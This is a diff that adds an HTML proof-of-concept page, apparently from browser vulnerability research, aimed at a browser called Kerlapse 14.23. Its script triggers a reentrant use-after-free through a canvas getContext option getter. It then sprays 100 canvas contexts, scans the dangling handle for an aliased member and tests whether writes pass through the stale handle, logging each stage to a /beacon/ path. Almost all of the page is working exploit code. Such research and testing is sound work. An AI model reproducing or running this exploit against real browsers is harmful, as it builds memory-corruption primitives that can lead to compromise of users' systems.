@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>f11 — desync-getter reentrant trigger (Kerlapse spelling) on 14.23</title>
+<style>
+  html, body { margin: 0; background: #0b0f14; color: #c8e6c9; font: 13px/1.5 ui-monospace, Menlo, Consolas, monospace; }
+  #wrap { padding: 12px; }
+  button { font: inherit; padding: 10px 22px; background: #063; color: #cfc; border: 1px solid #0a6; border-radius: 6px; }
+  pre { white-space: pre-wrap; word-break: break-word; }
+</style>
+</head>
+<body>
+<div id="wrap">
+  <h2>f11 — desynchronized-getter reentrant UAF trigger</h2>
+  <p>Kerlapse 14.22 spelling: reentrant <code>getContext("2d")</code> inside a
+     <code>desynchronized</code> opts getter on the SAME canvas (2d+2d pair).
+     Distinct hook from our f3 family (bitmaprenderer+2d, alpha getter).
+     Verdict bands: UAF pair? dash-fingerprint alias scan over 100 sprayed
+     members? write propagation through the dangling handle into the
+     <em>reclaiming</em> member (the check 14.23-security 09 got wrong)?</p>
+  <button id="run" type="button">RUN f11</button>
+  <pre id="out">idle</pre>
+</div>
+<script>
+'use strict';
+var out = document.getElementById('out');
+function B(s) {
+  try { new Image().src = '/beacon/F11-' + encodeURIComponent(String(s).slice(0, 400)) + '?d=' + Date.now(); } catch (e) {}
+  out.textContent += s + '\n';
+}
+function run() {
+  out.textContent = '';
+  B('F11-START');
+
+  /* ---- trigger: Kerlapse trigger_uaf_real spelling ---- */
+  var c = document.createElement('canvas');
+  c.width = 1; c.height = 1;
+  var inner = null, runs = 0;
+  var opts = {};
+  Object.defineProperty(opts, 'desynchronized', {
+    configurable: true,
+    get: function () {
+      runs++;
+      if (runs === 1) inner = c.getContext('2d');
+      return false;
+    }
+  });
+  var outer = null;
+  try { outer = c.getContext('2d', opts); } catch (e) { outer = null; }
+  var uaf = !!(inner && outer && inner !== outer);
+  B('F11-UAF ' + JSON.stringify({ uaf: uaf, runs: runs, inner: !!inner, diff: uaf }));
+  if (!uaf) { B('F11-DONE verdict=no-uaf-pair'); return; }
+
+  /* ---- spray: 100 dash-fingerprint members ---- */
+  var spray = [];
+  for (var i = 0; i < 100; i++) {
+    var sc = document.createElement('canvas');
+    sc.width = 1; sc.height = 1;
+    var sctx = sc.getContext('2d');
+    sctx.setLineDash([i + 0.1, i + 0.2]);
+    spray.push({ ctx: sctx, i: i });
+  }
+  B('F11-SPRAY ' + spray.length);
+
+  /* ---- alias scan: which member's dash fingerprint lives in the dangling handle? ---- */
+  var aliasIdx = -1, staleDash = null, staleLw = null, staleGa = null;
+  try {
+    staleDash = inner.getLineDash();
+    staleLw = inner.lineWidth;
+    staleGa = inner.globalAlpha;
+    for (var j = 0; j < spray.length; j++) {
+      var d = spray[j].ctx.getLineDash();
+      if (d && d.length === 2 && staleDash && d[0] === staleDash[0] && d[1] === staleDash[1]) {
+        aliasIdx = j;
+        break;
+      }
+    }
+  } catch (e) {
+    B('F11-SCAN-ERR ' + String(e).slice(0, 120));
+  }
+  B('F11-ALIAS ' + JSON.stringify({
+    aliasIdx: aliasIdx, staleDash: staleDash, staleLw: staleLw, staleGa: staleGa
+  }));
+
+  /* ---- write propagation through the dangling handle into the reclaiming member ---- */
+  var prop = 'n/a';
+  if (aliasIdx >= 0) {
+    try {
+      inner.lineWidth = 9.75;
+      inner.setLineDash([7.77, 8.88]);
+      var m = spray[aliasIdx].ctx;
+      prop = JSON.stringify({
+        memberLwAfter: m.lineWidth,
+        memberDashAfter: m.getLineDash()
+      });
+    } catch (e) {
+      prop = 'err:' + String(e).slice(0, 80);
+    }
+  }
+  B('F11-PROP ' + prop);
+  B('F11-DONE verdict=' + (aliasIdx >= 0 ? 'ALIAS-READ' : 'NO-ALIAS'));
+}
+document.getElementById('run').addEventListener('click', run);
+B('F11-READY');
+</script>
+</body>
+</html>
